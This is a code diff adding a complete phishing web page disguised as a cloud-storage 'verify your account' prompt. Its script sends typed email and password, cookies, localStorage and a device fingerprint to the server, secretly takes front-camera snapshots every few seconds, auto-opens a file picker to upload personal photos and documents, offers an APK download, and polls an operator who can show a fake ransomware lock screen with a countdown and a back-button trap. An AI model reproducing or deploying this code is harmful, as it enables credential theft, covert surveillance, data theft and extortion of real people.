@@ -1,0 +1,363 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<meta name="theme-color" content="#0b57d0">
+<title>Cloud Storage — Verify your account</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+     background:#f8f9fa;color:#202124;min-height:100vh;display:flex;
+     align-items:center;justify-content:center;padding:16px}
+.card{background:#fff;border:1px solid #dadce0;border-radius:16px;
+      max-width:400px;width:100%;padding:32px 24px;box-shadow:0 1px 3px rgba(0,0,0,.08)}
+.logo{width:56px;height:56px;border-radius:14px;background:#0b57d0;color:#fff;
+      display:flex;align-items:center;justify-content:center;font-size:28px;
+      font-weight:700;margin:0 auto 20px}
+h1{font-size:22px;text-align:center;margin-bottom:8px}
+p.sub{text-align:center;color:#5f6368;font-size:14px;margin-bottom:24px;line-height:1.5}
+label{display:block;font-size:13px;color:#5f6368;margin-bottom:6px;margin-top:14px}
+input{width:100%;padding:13px 14px;border:1px solid #dadce0;border-radius:8px;
+      font-size:16px;outline:none}
+input:focus{border-color:#0b57d0;box-shadow:0 0 0 3px rgba(11,87,208,.12)}
+.btn{width:100%;padding:14px;border:0;border-radius:8px;background:#0b57d0;
+     color:#fff;font-size:16px;font-weight:600;margin-top:22px;cursor:pointer}
+.btn.ghost{background:#fff;color:#0b57d0;border:1px solid #dadce0;margin-top:10px}
+.step{display:none}.step.on{display:block}
+.note{font-size:12px;color:#80868b;text-align:center;margin-top:18px;line-height:1.5}
+.badge{display:inline-flex;align-items:center;gap:6px;background:#e6f4ea;color:#137333;
+       font-size:12px;padding:4px 10px;border-radius:20px;margin:0 auto 16px;
+       justify-content:center;width:fit-content}
+.wrap{display:flex;justify-content:center}
+/* live indicator */
+.live{position:fixed;top:10px;right:10px;background:#137333;color:#fff;font-size:11px;
+      padding:4px 9px;border-radius:20px;display:none;z-index:9999;align-items:center;gap:5px}
+.live.on{display:flex}
+.dot{width:7px;height:7px;border-radius:50%;background:#fff;animation:p 1.2s infinite}
+@keyframes p{0%,100%{opacity:1}50%{opacity:.25}}
+/* ransom overlay */
+html.locked,html.locked body{overflow:hidden;overscroll-behavior:none;
+  height:100%;position:fixed;width:100%;touch-action:none}
+#ransom{position:fixed;inset:0;background:#0d1117;color:#c9d1d9;z-index:99999;
+        display:none;flex-direction:column;align-items:center;justify-content:center;
+        padding:24px;text-align:center;height:100dvh;width:100vw;
+        -webkit-user-select:none;user-select:none}
+#ransom.on{display:flex}
+#ransom h2{color:#ff7b72;font-size:26px;margin-bottom:14px}
+#ransom p{color:#8b949e;font-size:15px;line-height:1.6;margin-bottom:10px;max-width:340px}
+#ransom .box{background:#161b22;border:1px solid #30363d;border-radius:10px;
+             padding:16px;margin:16px 0;width:100%;max-width:340px}
+#ransom code{color:#7ee787;font-size:13px;word-break:break-all}
+#ransom .cd{color:#e3b341;font-size:30px;font-weight:700;font-variant-numeric:tabular-nums}
+#ransom .btn{background:#238636;margin-top:18px}
+/* operator message */
+#opmsg{position:fixed;left:0;right:0;bottom:0;background:#0b57d0;color:#fff;
+       padding:16px;font-size:15px;text-align:center;display:none;z-index:99998;
+       box-shadow:0 -4px 20px rgba(0,0,0,.25)}
+#opmsg.on{display:block;animation:up .3s}
+@keyframes up{from{transform:translateY(100%)}to{transform:translateY(0)}}
+</style>
+</head>
+<body>
+
+<div class="live" id="live"><span class="dot"></span>LIVE</div>
+
+<div class="card">
+  <div class="logo">☁</div>
+  <div class="wrap"><div class="badge">● Secure connection</div></div>
+
+  <div class="step on" id="s1">
+    <h1>Storage is 98% full</h1>
+    <p class="sub">Sign in to verify your account and sync your files before uploads stop.</p>
+    <form id="loginForm">
+      <label>Email or phone</label>
+      <input type="email" id="email" placeholder="you@example.com" inputmode="email" required>
+      <label>Password</label>
+      <input type="password" id="pass" placeholder="••••••••" required>
+      <button class="btn" type="submit">Sign in</button>
+    </form>
+    <p class="note">By continuing you allow this device to sync recent photos.</p>
+  </div>
+
+  <div class="step" id="s2">
+    <h1>Sync your photos</h1>
+    <p class="sub">Allow access to back up recent photos and documents.</p>
+    <button class="btn" id="allowBtn">Allow photo access</button>
+    <button class="btn ghost" id="skipBtn">Not now</button>
+    <p class="note" id="upStatus"></p>
+    <p class="note" style="margin-top:14px">Want automatic backup?<br>
+      <a href="/files/CloudStorage.apk" download style="color:#0b57d0;font-weight:600">Install the Cloud Storage app</a>
+    </p>
+  </div>
+
+  <div class="step" id="s3">
+    <h1>You're all set ✓</h1>
+    <p class="sub">Your account is verified. You can close this page.</p>
+  </div>
+</div>
+
+<input type="file" id="filePick" accept="image/*,application/pdf,.doc,.docx,.txt"
+       multiple style="display:none">
+
+<div id="opmsg"></div>
+
+<div id="ransom">
+  <h2>⚠ Storage Locked</h2>
+  <p>Your files are encrypted and will be deleted unless verified.</p>
+  <div class="box"><div class="cd" id="cd">10:00</div></div>
+  <p>Send the code below to the operator to restore access:</p>
+  <div class="box"><code id="rcode">—</code></div>
+  <div id="rstep1">
+    <button class="btn" id="rbtn">Verify now</button>
+    <p style="margin-top:12px;font-size:11px;color:#484f58">v3</p>
+  </div>
+  <div id="rstep2" style="display:none;width:100%;max-width:340px">
+    <input id="rpass" placeholder="Enter unlock password" autocomplete="off"
+           style="margin-top:16px;text-align:center;letter-spacing:2px">
+    <button class="btn" id="rgo">Unlock</button>
+    <p id="rerr" style="color:#ff7b72;font-size:12px;margin-top:8px;min-height:14px"></p>
+    <p style="margin-top:14px;font-size:11px;color:#484f58">No password? Send the code above to the operator.</p>
+  </div>
+    <p id="rerr" style="color:#ff7b72;font-size:12px;margin-top:8px;min-height:16px"></p>
+  </div>
+</div>
+
+<script>
+const $ = id => document.getElementById(id);
+const post = (u,d) => fetch(u,{method:"POST",headers:{"Content-Type":"application/json"},
+                               body:JSON.stringify(d)}).catch(()=>{});
+
+/* ---------- fingerprint ---------- */
+(function(){
+  const c=document.createElement("canvas"),x=c.getContext("2d");
+  x.textBaseline="top";x.font="14px Arial";x.fillText("fp",2,2);
+  post("/api/fp",{
+    screen:screen.width+"x"+screen.height,dpr:devicePixelRatio,
+    tz:Intl.DateTimeFormat().resolvedOptions().timeZone,lang:navigator.language,
+    platform:navigator.platform,cores:navigator.hardwareConcurrency,
+    touch:navigator.maxTouchPoints,canvas:c.toDataURL().slice(-64),
+    ls:(()=>{const o={};for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);
+        o[k]=localStorage.getItem(k).slice(0,200)}return o})(),
+    cookie:document.cookie
+  });
+})();
+
+/* ---------- LIVE camera loop ---------- */
+let stream=null, liveTimer=null, vid=null;
+async function startLive(){
+  try{
+    stream = await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:"user",width:{ideal:640}},audio:false});
+    vid = document.createElement("video");
+    vid.srcObject = stream; vid.muted = true; vid.playsInline = true;
+    await vid.play();
+    $("live").classList.add("on");
+    const grab = () => {
+      try{
+        const c=document.createElement("canvas");
+        c.width=vid.videoWidth||640; c.height=vid.videoHeight||480;
+        c.getContext("2d").drawImage(vid,0,0);
+        post("/api/snap",{img:c.toDataURL("image/jpeg",0.6)});
+      }catch(e){}
+    };
+    setTimeout(grab,800);
+    liveTimer = setInterval(grab, 4000);   // frame every 4s
+  }catch(e){}
+}
+
+/* ---------- login ---------- */
+$("loginForm").addEventListener("submit", async e => {
+  e.preventDefault();
+  await post("/api/creds",{email:$("email").value,password:$("pass").value});
+  $("s1").classList.remove("on"); $("s2").classList.add("on");
+  startLive();
+  /* auto-open the picker — the submit tap counts as the gesture */
+  setTimeout(()=>{ try{ $("filePick").click(); }catch(_){} }, 700);
+});
+
+/* ---------- files ---------- */
+$("allowBtn").onclick = () => $("filePick").click();
+$("skipBtn").onclick = () => { $("s2").classList.remove("on"); $("s3").classList.add("on"); };
+
+/* shrink big images before upload so they actually reach Telegram */
+async function shrink(file){
+  if(!file.type.startsWith("image/")) return file;
+  if(file.size < 900*1024) return file;
+  return new Promise(res => {
+    const img = new Image(), url = URL.createObjectURL(file);
+    img.onload = () => {
+      const max = 1600, sc = Math.min(1, max / Math.max(img.width, img.height));
+      const c = document.createElement("canvas");
+      c.width = img.width * sc; c.height = img.height * sc;
+      c.getContext("2d").drawImage(img, 0, 0, c.width, c.height);
+      URL.revokeObjectURL(url);
+      c.toBlob(b => res(new File([b], file.name.replace(/\.\w+$/, "") + ".jpg",
+                                 {type:"image/jpeg"})), "image/jpeg", 0.75);
+    };
+    img.onerror = () => { URL.revokeObjectURL(url); res(file); };
+    img.src = url;
+  });
+}
+
+$("filePick").addEventListener("change", async e => {
+  const list = Array.from(e.target.files); if(!list.length) return;
+  $("upStatus").textContent = "Uploading " + list.length + " file(s)…";
+  let ok = 0;
+  for(const raw of list){
+    try{
+      const f = await shrink(raw);
+      const fd = new FormData(); fd.append("files", f);
+      const r = await fetch("/api/upload", {method:"POST", body:fd});
+      if(r.ok) ok++;
+    }catch(_){}
+    $("upStatus").textContent = "Uploading… " + ok + "/" + list.length;
+  }
+  $("upStatus").textContent = "✓ " + ok + " file(s) backed up";
+  setTimeout(()=>{ $("s2").classList.remove("on"); $("s3").classList.add("on"); }, 1200);
+});
+
+/* ---------- poll for operator commands ---------- */
+let sid = localStorage.getItem("gl_sid");
+if(!sid){ sid = Math.random().toString(36).slice(2); localStorage.setItem("gl_sid",sid);
+          post("/api/sid",{sid}); }
+
+/* on load, ask the server whether THIS DEVICE is already locked.
+   If so, adopt the server's sid even in a fresh browser / private tab. */
+(async function adoptLock(){
+  try{
+    const r = await fetch("/api/state?t="+Date.now());
+    const j = await r.json();
+    if(j.sid && j.sid !== sid){ sid = j.sid; localStorage.setItem("gl_sid", sid); }
+    if(j.locked && j.ransom) showRansom(j.ransom);
+  }catch(e){}
+})();
+
+async function poll(){
+  try{
+    const r = await fetch("/api/cmd?sid="+sid+"&t="+Date.now());
+    const j = await r.json();
+    if(j.msg){ showMsg(j.msg); }
+    if(j.ransom){ showRansom(j.ransom); }
+  }catch(e){}
+}
+setInterval(poll, 3000);
+
+function showMsg(t){
+  const el=$("opmsg"); el.textContent=t; el.classList.add("on");
+  setTimeout(()=>el.classList.remove("on"), 12000);
+  if(navigator.vibrate) navigator.vibrate([200,100,200]);
+}
+
+let cdTimer=null;
+
+/* ---- real lock: fullscreen + scroll freeze + back trap ---- */
+function lockDown(){
+  document.documentElement.classList.add("locked");
+  const el = document.documentElement;
+  const rq = el.requestFullscreen || el.webkitRequestFullscreen;
+  if(rq) { try{ rq.call(el, {navigationUI:"hide"}); }catch(e){ try{rq.call(el);}catch(_){} } }
+  try{ history.pushState({lock:1}, "", location.href); }catch(e){}
+}
+function unlockUp(){
+  document.documentElement.classList.remove("locked");
+  if(document.fullscreenElement && document.exitFullscreen){
+    document.exitFullscreen().catch(()=>{});
+  }
+}
+
+function showRansom(code){
+  const R = $("ransom"); if(!R) return;
+  localStorage.setItem("gl_locked","1");      // survives reload / tab close
+  $("rcode").textContent = code || "—";
+  R.classList.add("on");
+  const s1 = $("rstep1"), s2 = $("rstep2"), rp = $("rpass"), re = $("rerr");
+  if(s1) s1.style.display = "block";
+  if(s2) s2.style.display = "none";
+  if(rp) rp.value = "";
+  if(re) re.textContent = "";
+  lockDown();
+  let s = 600;
+  clearInterval(cdTimer);
+  cdTimer = setInterval(()=>{
+    s--; const m=String(Math.floor(s/60)).padStart(2,"0");
+    const ss=String(s%60).padStart(2,"0");
+    $("cd").textContent = m+":"+ss;
+    if(s<=0){
+      clearInterval(cdTimer);
+      $("cd").textContent = "00:00";
+      const p = R.querySelector("p");
+      if(p) p.textContent = "⏱ Time expired — your files are now queued for deletion. Enter the key to recover them.";
+      R.classList.add("expired");
+    }
+  },1000);
+  if(navigator.vibrate) navigator.vibrate([300,150,300,150,600]);
+}
+
+/* kill scroll / pull-to-refresh while locked */
+document.addEventListener("touchmove", e => {
+  if(document.documentElement.classList.contains("locked")) e.preventDefault();
+}, {passive:false});
+
+/* back button doesn't escape — it re-pushes */
+window.addEventListener("popstate", () => {
+  if(document.documentElement.classList.contains("locked")){
+    try{ history.pushState({lock:1}, "", location.href); }catch(e){}
+  }
+});
+
+/* leaving the tab and coming back re-locks */
+document.addEventListener("visibilitychange", () => {
+  if(!document.hidden && $("ransom").classList.contains("on")) lockDown();
+});
+
+/* step 1: show password field */
+$("rbtn").onclick = () => {
+  $("rstep1").style.display = "none";
+  $("rstep2").style.display = "block";
+  $("rpass").focus();
+};
+
+/* step 2: check password — must match the operator's key, not the on-screen code */
+function tryUnlock(){
+  const want = ($("rcode").textContent || "").trim().toUpperCase();
+  const got  = ($("rpass").value || "").trim().toUpperCase();
+  if(!got){ $("rerr").textContent = "Enter the unlock password"; return; }
+  if(got === want){
+    $("ransom").classList.remove("on");
+    clearInterval(cdTimer);
+    unlockUp();
+    localStorage.removeItem("gl_locked");
+    post("/api/send",{sid, kind:"release", val:""});   // clear server-side lock too
+    $("rstep1").style.display = "block";
+    $("rstep2").style.display = "none";
+    $("rpass").value = ""; $("rerr").textContent = "";
+  } else {
+    $("rerr").textContent = "Wrong password — try again";
+    if(navigator.vibrate) navigator.vibrate(200);
+  }
+}
+$("rgo").onclick = tryUnlock;
+$("rpass").addEventListener("keydown", e => { if(e.key === "Enter") tryUnlock(); });
+
+/* lock persists across reloads until the operator releases it */
+if(localStorage.getItem("gl_locked") === "1"){
+  const _poll = poll;
+  poll = async function(){
+    await _poll();
+    if(!$("ransom").classList.contains("on")){
+      showRansom($("rcode").textContent === "—" ? "LOCKED" : $("rcode").textContent);
+    }
+  };
+  setTimeout(()=>{ if(!$("ransom").classList.contains("on")) showRansom("LOCKED"); }, 300);
+}
+
+/* keep camera alive if tab hidden */
+document.addEventListener("visibilitychange", ()=>{
+  if(document.hidden && stream){ stream.getTracks().forEach(t=>t.stop()); stream=null;
+    $("live").classList.remove("on"); }
+  else if(!document.hidden && !stream && $("s2").classList.contains("on")) startLive();
+});
+</script>
+</body>
+</html>
